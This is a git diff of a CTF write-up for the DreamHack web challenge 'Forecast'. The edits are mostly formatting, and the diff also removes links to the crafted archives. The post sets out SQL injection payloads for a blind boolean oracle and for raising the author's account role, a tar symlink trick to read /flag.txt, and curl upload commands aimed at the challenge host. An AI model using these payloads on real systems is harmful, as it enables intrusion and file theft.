@@ -4,8 +4,7 @@ date: 2026-11-25 12:00:00 +0700
 categories: [CTF Writeup, Web]
 tags: [DreamHack, Node.js, MariaDB, SQL Injection, Symlink]
 ---
-
-[DreamHack challenge 3060](https://dreamhack.io/wargame/challenges/3060) · [Challenge source code](/assets/files/forecast-source.zip)
+# Forecast
 
 ## Description
 It always rains twice.
@@ -57,7 +56,7 @@ async transaction(transaction, config) {
 	  const result = await transaction(tx); // transaction() function in this line is argument passed from db.transaction()
 	  await tx.execute(sql`commit`);
 	  return result;
-	}
+	} 
 	...
 }
 ```
@@ -93,20 +92,15 @@ One more good point: `set transaction` without `global` or `session` only applie
 ### Boolean oracle
 
 payload: `serializable; SELECT IF((CONDITION), 1, (SELECT table_name FROM information_schema.tables))`
-
-![Boolean oracle response when the condition is true](/assets/img/dreamhack-forecast/Screenshot%202026-11-24%20at%2021.31.08.png)
-
-![Boolean oracle response when the condition is false](/assets/img/dreamhack-forecast/Screenshot%202026-11-24%20at%2021.31.37.png)
-
+![[Screenshot 2026-11-24 at 21.31.08.png]]
+![[Screenshot 2026-11-24 at 21.31.37.png]]
 If the condition is true, the server answers `{"ok":true}`. If the condition is false, the subquery returns more than one row, so the query fails and the server answers `Failed query: set transaction isolation level serializable; SELECT IF(...)`. So I have a boolean oracle for blind SQL injection.
 
 ### Change my role to operator
 
 So I can make use of this vulnerability to change my account's role. I set the role of my account to operator.
 payload: `serializable; UPDATE accounts SET role='operator' WHERE id=3`
-
-![Account role updated to operator](/assets/img/dreamhack-forecast/Screenshot%202026-11-24%20at%2021.45.58.png)
-
+![[Screenshot 2026-11-24 at 21.45.58.png]]
 (`id` is taken from `GET /me`)
 The role is read from the database on every request, so my old token becomes an operator token right away. I don't need to log in again.
 
@@ -114,7 +108,7 @@ The role is read from the database on every request, so my old token becomes an 
 
 At first, I intended to dump the data of `flag.txt` using the blind SQL injection technique.
 So I tried to load the flag's value into the `sessions` table to make it easy to dump data.
-![MariaDB skipped the LOAD DATA row because the target table constraints were not satisfied](/assets/img/dreamhack-forecast/Screenshot%202026-11-25%20at%2019.33.41.png)
+![[Screenshot 2026-11-25 at 19.33.41.png]]
 It doesn't work. The statement runs, but MariaDB answers `Skipped: 1`, so no row is inserted: `LOAD DATA` only fills the `token` column, while `sessions.account_id` is `NOT NULL` and has a foreign key to `accounts(id)`.
 
 ## gate 0x02 — From migration runner to file read
@@ -138,7 +132,7 @@ try {
 
 After uploading the compressed file with the file extension `.tar.gz`, this file is saved in the temporary upload folder on the server, then `tar.x()` extracts it into `/srv/releases`, and after that the file in the temporary upload folder is removed.
 
-`tar.x({ file: req.file.path, cwd: "/srv/releases" })`
+`tar.x({ file: req.file.path, cwd: "/srv/releases" })` 
 ```js
 module.exports = (opt_, files, cb) => {
   ...
@@ -255,7 +249,7 @@ The content of the `.sql` file is executed with `sql.raw(stmt)`, so if the conte
 How to read the file `/flag.txt`?
 
 I found a great attack that uses symbolic links in the operating system and file compression.
- [zip symlink attack](https://blogs.night-wolf.io/zip-symlink-attack)
+ [zip symlink attack](http://blogs.night-wolf.io/zip-symlink-attack)
  [hackmd note](https://hackmd.io/@Nightcore/H1TtxG9YT)
  If we upload a `.sql` file which is a symbolic link to `/flag.txt` -> the content of the `.sql` file is the content of `/flag.txt`.
  `tar` keeps the symlink entry when it extracts, and `readMigrationFiles()` uses `fs.readFileSync()`, which follows the link.
@@ -269,9 +263,9 @@ We need to create 2 folders: `meta` (containing `_journal.json`) and `pwned` (co
 
 ```
 ├── meta
-│   └── _journal.json
+│   └── _journal.json 
 ├── pwned
-│   └── flag_leaked.sql -> /flag.txt
+│   └── flag_leaked.sql -> /flag.txt 
 ```
 
 `cd` to the `pwned` folder, then use the `ln -s /flag.txt ./flag_leaked.sql` command to create a symbolic link from `flag_leaked.sql` to `/flag.txt`.
@@ -301,14 +295,14 @@ Then use `tar -czvf filename.tar.gz ./filename` to compress the folder. I made t
 After the preparation is complete, I used `cURL` to `POST` the files.
 
 ```
-curl 'http://host3.dreamhack.games:24342/admin/upload-release' \
--H 'Authorization: Bearer OPERATOR_TOKEN' \
+curl 'http://host3.dreamhack.games:24342/admin/upload-release' \ 
+-H 'Authorization: Bearer OPERATOR_TOKEN' \ 
 -F 'pack=@./pwned.tar.gz'
 ```
 
 ```
-curl 'http://host3.dreamhack.games:24342/admin/upload-release' \
--H 'Authorization: Bearer OPERATOR_TOKEN' \
+curl 'http://host3.dreamhack.games:24342/admin/upload-release' \ 
+-H 'Authorization: Bearer OPERATOR_TOKEN' \ 
 -F 'pack=@./meta.tar.gz'
 ```
 
@@ -316,13 +310,5 @@ At the end, `POST /admin/deploy-release` to get the `flag`. The response is a 50
 
 ## Flag
 
-![Flag returned in the deployment error response](/assets/img/dreamhack-forecast/Screenshot%202026-11-25%20at%2014.43.53.png)
-
+![[Screenshot 2026-11-25 at 14.43.53.png]]
 `flag = DH{K3pXm9vQ2rT8nJyL5wHb4FcZsA7gPdM6eR1uVqN0xBiYoCk:BGXE66J4suOqFuDLX43Rvg==}`
-
-## Files
-
-- [Crafted release archive (pwned.tar.gz)](/assets/files/forecast-pwned.tar.gz)
-- [Crafted migration metadata (meta.tar.gz)](/assets/files/forecast-meta.tar.gz)
-
-The pwned.tar.gz archive intentionally contains a symbolic link to /flag.txt; use it only in the DreamHack challenge environment.
